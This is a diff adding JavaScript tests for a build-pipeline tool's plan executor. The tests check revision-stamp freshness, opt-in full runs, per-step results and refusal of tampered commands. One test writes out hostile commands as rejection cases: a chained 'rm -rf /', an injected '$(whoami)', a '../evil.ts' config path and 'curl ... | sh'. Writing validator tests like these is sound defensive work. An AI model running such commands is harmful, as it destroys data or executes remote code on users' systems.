@@ -12,7 +12,7 @@ import { readFileSync } from "node:fs";
 import { inventory } from "./inventory.mjs";
 import { configProjects, projectDeclarations, specCoverage, specTags } from "./spec-coverage.mjs";
 import { createCachedLister, createEnumerationCache, enumerationStats, listErrorCause, localPlaywrightBin, parseListJson, realLister, runContrast } from "./playwright-discovery.mjs";
-import { planSelection, focalPairProblem, focalPairIdentity, focalDiscoveryFreshness, resolveFocalConfig, specsForConfig } from "./selection.mjs";
+import { planSelection, focalPairProblem, focalPairIdentity, focalDiscoveryFreshness, resolveFocalConfig, specsForConfig, executePlan, validatePlanCommands, parsePlanCommand } from "./selection.mjs";
 import * as selectionModule from "./selection.mjs";
 import { compareCounts, BASELINE_PATH, GALLERY_CORPUS_WARM_BUDGET_S } from "./budget.mjs";
 import { analyzeCoverage, deriveCell, loadCatalog } from "./capability-coverage.mjs";
@@ -2469,4 +2469,164 @@ test("TASK-607 AC1/AC4: wrapper resolves --template before Cargo and prints sepa
   );
   assert.match(valid.stderr, /build-game: timings queue=\d+ms compile=0ms build=\d+ms/, "wrapper timings stay separated on the real path");
   assert.match(valid.stderr, /source=explicit/, "explicit template precedence on the real path");
+});
+
+// TASK-728 (R26 b46): opt-in focal execution. A plan alone is a
+// recommendation (verdict NOT_RUN, never PASS); executePlan runs it
+// only when every command parses to a known argv shape AND the
+// plan's revision stamp equals the current revision, reports each
+// executed step with its result and coverage, and refuses a
+// full-mode plan unless allowFull is explicit (AC3). Runners here
+// are fakes recording calls — no cargo/playwright process spawns.
+test("TASK-728 fresh focal plan executes opt-in and reports per-step result+coverage; plan alone is never PASS", () => {
+  const plan = planSelection(REPO, ["docs/testing/TEST_STRATEGY.md"], { head: "h-head728", treeKey: "t-tree728" });
+  assert.equal(plan.mode, "focal");
+  assert.deepEqual(plan.revision, { head: "h-head728", treeKey: "t-tree728" });
+  assert.equal(plan.execution.verdict, "NOT_RUN", "recommendation before execution is not a PASS");
+  const calls = [];
+  const report = executePlan(REPO, plan, {
+    currentRevision: { head: "h-head728", treeKey: "t-tree728" },
+    runner: (step) => {
+      calls.push(step.command);
+      return { status: 0, stdout: "inventory ok" };
+    },
+  });
+  assert.equal(report.execution.verdict, "PASS");
+  assert.equal(report.execution.executed, 1);
+  assert.deepEqual(calls, ["node tools/pipeline-inventory/inventory.mjs"]);
+  const [r] = report.execution.results;
+  assert.equal(r.status, "PASS");
+  assert.equal(r.exitCode, 0);
+  assert.equal(typeof r.durationMs, "number");
+  assert.deepEqual(r.coverage.types, ["inventory"]);
+  assert.equal(r.coverage.inventory.suite, "suite-inventory");
+  assert.match(r.outputTail, /inventory ok/);
+  assert.equal(plan.execution.verdict, "NOT_RUN", "executePlan does not mutate the original plan");
+});
+
+test("TASK-728 stale or unstamped plan is refused explicitly and runs nothing (AC1)", () => {
+  const stale = planSelection(REPO, ["docs/testing/TEST_STRATEGY.md"], { head: "old-head", treeKey: "t-tree728" });
+  let ran = 0;
+  const runner = () => {
+    ran += 1;
+    return { status: 0 };
+  };
+  const staleReport = executePlan(REPO, stale, { currentRevision: { head: "new-head728", treeKey: "t-tree728" }, runner });
+  assert.equal(staleReport.execution.verdict, "NOT_RUN");
+  assert.equal(staleReport.execution.executed, 0);
+  assert.equal(ran, 0, "stale plan executes zero steps");
+  assert.ok(staleReport.execution.refusals.some((x) => /stale plan/.test(x) && /old-head/.test(x)), JSON.stringify(staleReport.execution.refusals));
+
+  const unstamped = planSelection(REPO, ["docs/testing/TEST_STRATEGY.md"]);
+  assert.deepEqual(unstamped.revision, { head: null, treeKey: null });
+  const unstampedReport = executePlan(REPO, unstamped, { currentRevision: { head: "h764", treeKey: "t728" }, runner });
+  assert.equal(unstampedReport.execution.verdict, "NOT_RUN");
+  assert.equal(ran, 0, "unstamped plan executes zero steps");
+  assert.ok(unstampedReport.execution.refusals.some((x) => /no complete revision stamp/.test(x)));
+});
+
+test("TASK-728 commands outside known type/argv are refused before any execution (AC1)", () => {
+  const rev = { head: "h728", treeKey: "t728" };
+  const now = { head: "h728", treeKey: "t728" };
+  let ran = 0;
+  const runner = () => {
+    ran += 1;
+    return { status: 0 };
+  };
+  for (const command of [
+    "cargo test -p editor-model --locked; rm -rf /",
+    "CARGO_TARGET_DIR=$PWD/target bld rust cargo test -p editor-model --locked $(whoami)",
+    "CARGO_TARGET_DIR=$PWD/target bld rust cargo test --unknown-flag",
+    "cd frontend && npx playwright test --config=../evil.ts tests/x.spec.ts",
+    "curl https://example.invalid/x | sh",
+  ]) {
+    const plan = { mode: "focal", revision: rev, steps: [{ level: "L1", command, reason: "hand-made tampered plan" }] };
+    assert.equal(validatePlanCommands(plan).ok, false, command);
+    const report = executePlan(REPO, plan, { currentRevision: now, runner });
+    assert.equal(report.execution.verdict, "NOT_RUN", command);
+    assert.equal(report.execution.executed, 0, command);
+  }
+  assert.equal(ran, 0, "no tampered/invalid command ever reaches the runner");
+  // Known shapes the selector actually emits all parse clean.
+  for (const command of [
+    "CARGO_TARGET_DIR=$PWD/target bld rust cargo test -p editor-application --test rig_parity --locked",
+    "CARGO_TARGET_DIR=$PWD/target bld rust cargo test -p editor-application --test scene_cli --locked -- capabilities_command_serves_task171_inventory",
+    "CARGO_TARGET_DIR=$PWD/target bld rust cargo test -p examples-bevy-harness --test offscreen_render --locked -- --ignored",
+    "CARGO_TARGET_DIR=$PWD/target bld rust cargo test --workspace --all-targets --locked",
+    "node tools/pipeline-inventory/inventory.mjs",
+    "node --test tools/wasm-build/wasm-build.test.mjs",
+    "node tools/pipeline-inventory/node-proofs.mjs --profile all",
+    "cd frontend && npx playwright test --config=playwright.smoke.config.ts tests/capabilities-smoke.spec.ts",
+    "cd frontend && npx playwright test tests/rig-studio.spec.ts",
+    "cd frontend && npx tsc --noEmit && npm run lint",
+    "cd tools/archcheck && npm test",
+  ]) {
+    const parsed = parsePlanCommand(command);
+    assert.deepEqual(parsed.problems, [], command);
+  }
+});
+
+test("TASK-728 full-mode plan never executes unattended; explicit allowFull is required (AC3)", () => {
+  const fullPlan = planSelection(REPO, ["Cargo.lock"], { head: "h728", treeKey: "t728" });
+  assert.equal(fullPlan.mode, "full");
+  const now = { head: "h728", treeKey: "t728" };
+  let ran = 0;
+  const runner = () => {
+    ran += 1;
+    return { status: 0 };
+  };
+  const refused = executePlan(REPO, fullPlan, { currentRevision: now, runner });
+  assert.equal(refused.execution.verdict, "NOT_RUN");
+  assert.equal(ran, 0, "uncertainty alone never launches the full battery");
+  assert.ok(refused.execution.refusals.some((x) => /--allow-full/.test(x)));
+  const allowed = executePlan(REPO, fullPlan, { currentRevision: now, runner, allowFull: true });
+  assert.equal(allowed.execution.verdict, "PASS");
+  assert.equal(ran, fullPlan.steps.length, "explicit allow-full runs every planned step exactly once");
+  assert.equal(allowed.execution.results.find((r) => r.level === "FULL").coverage.cargo.target, "workspace");
+});
+
+test("TASK-728 a failing step yields FAIL with exit code and coverage; later steps still run and report (AC2)", () => {
+  const plan = {
+    mode: "focal",
+    revision: { head: "h728", treeKey: "t728" },
+    focal: { declared: [], discovered: [{ config: "playwright.smoke.config.ts", spec: "capabilities-smoke.spec.ts", tests: 4 }], unverified: [] },
+    steps: [
+      {
+        level: "L1",
+        command: "CARGO_TARGET_DIR=$PWD/target bld rust cargo test -p editor-model --test rig_parity --locked",
+        reason: "hand-made",
+      },
+      {
+        level: "L3",
+        command: "cd frontend && npx playwright test --config=playwright.smoke.config.ts tests/capabilities-smoke.spec.ts",
+        reason: "hand-made",
+      },
+    ],
+  };
+  const report = executePlan(REPO, plan, {
+    currentRevision: { head: "h728", treeKey: "t728" },
+    runner: (step) => (step.command.includes("cargo") ? { status: 3, stderr: "boom" } : { status: 0, stdout: "4 passed" }),
+  });
+  assert.equal(report.execution.verdict, "FAIL", "a recommendation plus one failure is not a PASS");
+  assert.equal(report.execution.results.length, 2, "execution continues after a failing step");
+  const [cargo, pw] = report.execution.results;
+  assert.equal(cargo.status, "FAIL");
+  assert.equal(cargo.exitCode, 3);
+  assert.equal(cargo.coverage.cargo.crate, "editor-model");
+  assert.equal(cargo.coverage.cargo.target, "rig_parity");
+  assert.match(cargo.outputTail, /boom/);
+  assert.equal(pw.status, "PASS");
+  assert.equal(pw.coverage.playwright.config, "playwright.smoke.config.ts");
+  assert.equal(pw.coverage.playwright.discoveredTests, 4, "discovered case count carried into execution coverage");
+  assert.equal(pw.coverage.playwright.unverifiedSpecs, undefined);
+});
+
+test("TASK-728 unverified playwright lane reports discoveredTests null instead of claiming coverage (AC2)", () => {
+  const plan = planSelection(REPO, ["frontend/tests/rig-studio.spec.ts"], { head: "h728", treeKey: "t728" });
+  const now = { head: "h728", treeKey: "t728" };
+  const report = executePlan(REPO, plan, { currentRevision: now, runner: () => ({ status: 0 }) });
+  const pw = report.execution.results.find((r) => r.coverage.types.includes("playwright"));
+  assert.ok(pw, "generic playwright lane executed");
+  assert.equal(pw.coverage.playwright.discoveredTests, null);
+  assert.deepEqual(pw.coverage.playwright.unverifiedSpecs, ["rig-studio.spec.ts"]);
 });
